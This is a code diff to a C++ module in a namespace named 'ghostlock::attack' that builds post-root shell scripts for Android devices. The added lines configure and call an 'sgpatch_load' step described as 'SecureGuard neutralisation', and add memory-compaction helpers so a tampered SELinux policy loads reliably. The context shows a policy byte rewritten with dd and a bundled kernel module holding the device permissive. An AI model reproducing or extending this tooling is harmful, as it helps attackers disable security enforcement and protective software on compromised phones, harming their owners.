@@ -302,6 +302,8 @@ namespace ghostlock::attack {
                 shell_quote(config::vr_ko_mode_name(cfg.vrko_selinux_block)) + "\n";
         text += "MODULE_PATH=" + shell_quote(cfg.module_path) + "\n";
         text += "MODULE_KO=" + shell_quote(cfg.module_ko) + "\n";
+        text += "SGPATCH_DIR=" + shell_quote(cfg.sgpatch_dir) + "\n";
+        text += std::string("SGPATCH_FORCE=") + (cfg.sgpatch_force ? "1" : "0") + "\n";
         std::string targets;
         for (size_t i = 0; i < cfg.handoff_targets.size(); ++i) {
             if (i > 0) targets += '\n';
@@ -624,6 +626,21 @@ namespace ghostlock::attack {
             "  CONFIG=$(printf '\\\\0%%03o' \"$((CONFIG | 192))\" || return 1)\n"
             "  printf '%%b' \"$CONFIG\" | dd of=\"$POLICY\" bs=1 seek=23 count=1 conv=notrunc\n"
             "}\n"
+            /* Memory headroom, measured not assumed (2026-11-29): the policy
+             * load's order-4 kmalloc fails on a fragmented buddy, not on a
+             * short free count. Log what the allocator has, reclaim page cache
+             * and compact before asking for the block. */
+            "mem_probe() {\n"
+            "  mf=$(awk '/^MemFree:/{print $2}' /proc/meminfo 2>/dev/null)\n"
+            "  ma=$(awk '/^MemAvailable:/{print $2}' /proc/meminfo 2>/dev/null)\n"
+            "  mb=$(awk '/zone *Normal/{print \"o0=\" $5 \" o3=\" $8 \" o4=\" $9 \" o5=\" $10}' /proc/buddyinfo 2>/dev/null)\n"
+            "  echo \"[*] mem: free_kb=${mf:-?} avail_kb=${ma:-?} normal=${mb:-?}\" >>\"$LOG\"\n"
+            "}\n"
+            "mem_prep() {\n"
+            "  sync\n"
+            "  echo 3 > /proc/sys/vm/drop_caches 2>/dev/null\n"
+            "  echo 1 > /proc/sys/vm/compact_memory 2>/dev/null\n"
+            "}\n"
             /* The module pipeline has no W1: load the bundled module before the
              * fixup, so the policy read/load below (and the Magisk patch) run
              * while the module holds the device permissive. On a W1 pipeline
@@ -641,6 +658,15 @@ namespace ghostlock::attack {
             "  done\n"
             "  echo \"[*] enforce after module=$(cat /sys/fs/selinux/enforce 2>/dev/null)\" >>\"$LOG\"\n"
             "fi\n"
+            /* SecureGuard neutralisation (plan §17,
+             * docs/analysis/secureguard-patch-plan.md): the shared handoff core
+             * defines sgpatch_load; call it early — before the policy fixup and
+             * the handoff — so the whole post-root phase (including a user's
+             * later `su` at the credential ioctl) runs against a patched guard.
+             * The core's own call inside handoff_run is a no-op after this one.
+             * Best-effort by decision (2026-11-29): log and continue. */
+            "sgpatch_load\n"
+            "mem_probe\n"
             "FIXUP_RC=1\n"
             "for i in $(seq 1 10); do\n"
             "  echo \"[*] fixup: attempt $i\" >>\"$LOG\"\n"
@@ -648,6 +674,8 @@ namespace ghostlock::attack {
             "    sleep 2\n"
             "    continue\n"
             "  fi\n"
+            "  mem_prep\n"
+            "  mem_probe\n"
             "  BEFORE_POLICYLOAD=$(od -An -tu4 -j12 -N4 /sys/fs/selinux/status 2>/dev/null | tr -d ' ')\n"
             "  load_policy \"$POLICY\" >>\"$LOG\" 2>&1 &\n"
             "  LPID=$!\n"
